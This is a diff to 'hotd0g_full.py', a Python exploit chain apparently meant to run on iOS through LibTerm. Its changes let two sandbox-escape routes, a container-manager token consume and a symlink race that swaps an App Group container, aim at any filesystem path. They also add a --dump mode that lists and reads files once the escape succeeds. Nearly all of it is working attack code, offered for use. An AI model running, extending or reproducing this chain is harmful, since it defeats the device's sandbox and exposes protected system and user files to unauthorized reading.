@@ -1,24 +1,35 @@
 #!/usr/bin/env python3
 # hotd0g full chain for iOS / LibTerm.
-# v1.8: race now refreshes container path every attempt (MCM container UUID drift).
-# Usage:  python3 hotd0g_full.py --version
-#         python3 hotd0g_full.py --probe
-#         python3 hotd0g_full.py --adv
-#         python3 hotd0g_full.py --race
-#         python3 hotd0g_full.py [target]
+# v1.9: --adv/--race accept TARGET; --dump to list + read files.
+# Usage:  python3 hotd0g_full.py --version | --probe
+#         python3 hotd0g_full.py --adv  [TARGET] [--dump]
+#         python3 hotd0g_full.py --race [TARGET] [--dump]
+#         python3 hotd0g_full.py /path --dump
 
 import ctypes
 import os
 import sys
 import threading
 
-VERSION = "1.8"
+VERSION = "1.9"
 
 if len(sys.argv) > 1 and sys.argv[1] == "--version":
     print("hotd0g_full v" + VERSION)
     sys.exit(0)
 
 RACE = "--race" in sys.argv[1:]
+
+ADV_TARGET = None
+if "--adv" in sys.argv[1:]:
+    _i = sys.argv.index("--adv")
+    if _i + 1 < len(sys.argv) and not sys.argv[_i + 1].startswith("--"):
+        ADV_TARGET = sys.argv[_i + 1]
+
+RACE_TARGET = None
+if RACE:
+    _i = sys.argv.index("--race")
+    if _i + 1 < len(sys.argv) and not sys.argv[_i + 1].startswith("--"):
+        RACE_TARGET = sys.argv[_i + 1]
 
 c_void = ctypes.c_void_p
 
@@ -482,9 +493,55 @@ def consume(scope):
     return h
 
 
+def read_preview(fp, limit=8192):
+    try:
+        sz = os.path.getsize(fp)
+    except OSError as ex:
+        log("[!] stat file:", fp, repr(ex))
+        return
+    log("[file]", fp, "size", sz)
+    try:
+        with open(fp, "rb") as fh:
+            data = fh.read(limit)
+    except OSError as ex:
+        log("[!] read file:", repr(ex))
+        return
+    try:
+        log(data.decode("utf-8", "replace")[:4000])
+    except Exception:
+        pass
+    log("[hex]", data[:256].hex())
+
+
+def show_target(p, dump=False):
+    log("[*] show target:", p)
+    if os.path.isdir(p):
+        try:
+            es = os.listdir(p)
+            log("[+] LISTED", len(es), "entries:", es[:100])
+            for nm in es[:100]:
+                fp = p + "/" + nm
+                try:
+                    st = os.stat(fp)
+                    log("   %-55s %d bytes" % (nm, st.st_size))
+                except OSError:
+                    log("   ", nm)
+            if dump:
+                for nm in es:
+                    fp = p + "/" + nm
+                    if os.path.isfile(fp):
+                        read_preview(fp)
+        except OSError as ex:
+            log("[!] listdir:", repr(ex))
+    elif os.path.isfile(p):
+        read_preview(p)
+    else:
+        log("[-] not found:", p)
+
+
 # ================= optional route: SystemGroup MobileGestalt (splork legacy) =================
 if "--adv" in sys.argv[1:]:
-    MG_CACHES = "/private/var/containers/Shared/SystemGroup/systemgroup.com.apple.mobilegestaltcache/Library/Caches"
+    MG_CACHES = ADV_TARGET or "/private/var/containers/Shared/SystemGroup/systemgroup.com.apple.mobilegestaltcache/Library/Caches"
     try:
         CM = ctypes.CDLL("/usr/lib/system/libsystem_containermanager.dylib")
     except OSError as ex:
@@ -585,18 +642,13 @@ if "--adv" in sys.argv[1:]:
         sys.exit("[-] no token from container_query")
     h = _consume(token.encode()) if _consume else -1
     log("[*] advance consume handle:", h)
-    log("[*] MG caches exists=%s readable=%s writable=%s" % (
-        os.path.exists(MG_CACHES), os.access(MG_CACHES, os.R_OK),
-        os.access(MG_CACHES, os.W_OK)))
     try:
-        log("[+] MG caches listdir:", os.listdir(MG_CACHES)[:10])
-        pl = MG_CACHES + "/com.apple.MobileGestalt.plist"
-        log("[*] plist exists:", os.path.exists(pl), "size:", os.path.getsize(pl) if os.path.exists(pl) else -1)
+        show_target(MG_CACHES, dump=("--dump" in sys.argv[1:]))
     except Exception as ex:
-        log("[-] MG listdir:", repr(ex))
+        log("[-] show_target:", repr(ex))
     sys.exit(0)
 
-# ================= phase 1: control =================
+# ================= phase 1: control getVoiceShortcutsWithCompletion: =================
 log("\n===== STAGE 1: control getVoiceShortcutsWithCompletion: =====")
 args = rpc("getVoiceShortcutsWithCompletion:", "v24@0:8@?16", [None],
            'v24@?0@"NSArray"8@"NSError"16')
@@ -717,6 +769,12 @@ except Exception as ex:
     log("[-] listdir failed:", repr(ex))
 log("[*] done")
 
+if "--dump" in sys.argv[1:] and not RACE:
+    try:
+        show_target(TARGET, dump=True)
+    except Exception as ex:
+        log("[-] show_target:", repr(ex))
+
 # ================= --race: SystemGroup MobileGestalt via App Group swap (27.3+) =================
 if RACE:
     import time
@@ -725,6 +783,20 @@ if RACE:
     AP = "/private/var/mobile/Containers/Shared/AppGroup"
     MGC = "/private/var/containers/Shared/SystemGroup/systemgroup.com.apple.mobilegestaltcache"
     MGG = MGC + "/Library/Caches"
+    RACE_LINK = MGC
+    if RACE_TARGET:
+        STAGE = AP + "/.hotd0g_stage_%d" % os.getpid()
+        try:
+            os.makedirs(STAGE + "/Library", exist_ok=True)
+            _sc = STAGE + "/Library/Caches"
+            if os.path.islink(_sc):
+                os.unlink(_sc)
+            if not os.path.lexists(_sc):
+                os.symlink(RACE_TARGET, _sc)
+            RACE_LINK = STAGE
+            log("[*] race stage:", STAGE, "Library/Caches ->", RACE_TARGET)
+        except OSError as ex:
+            log("[!] race stage:", repr(ex))
     log("\n===== RACE: SystemGroup MobileGestalt via App Group container swap =====")
 
     try:
@@ -883,7 +955,7 @@ if RACE:
             if os.path.lexists(sym):
                 os.unlink(sym)
             try:
-                os.symlink(MGC, sym)
+                os.symlink(RACE_LINK, sym)
             except OSError as ex:
                 log("[!] symlink:", repr(ex))
                 break
@@ -952,7 +1024,8 @@ if RACE:
             log("attempt %d delay=%d res=%s path=%s token=%s dt_swap=%.0f dur=%.0f" % (
                 attempt, delay, out.get("res"), path, "yes" if tok else "no",
                 dt_swap, dur))
-            if tok and "systemgroup.com.apple.mobilegestaltcache" in tok:
+            _want = RACE_TARGET if RACE_TARGET else "systemgroup.com.apple.mobilegestaltcache"
+            if tok and _want in tok:
                 token = tok
                 log("[*] RACE WIN token path:",
                     next((p for p in tok.split(";") if p.startswith("/")), "?"))
@@ -972,6 +1045,9 @@ if RACE:
         sys.exit("[-] race: no MobileGestalt token")
     h = _consume(token.encode()) if _consume else -1
     log("[*] race consume handle:", h)
+    if RACE_TARGET:
+        show_target(RACE_TARGET, dump=("--dump" in sys.argv[1:]))
+        sys.exit(0)
     log("[*] MG caches exists=%s readable=%s writable=%s" % (
         os.path.exists(MGG), os.access(MGG, os.R_OK), os.access(MGG, os.W_OK)))
     try:
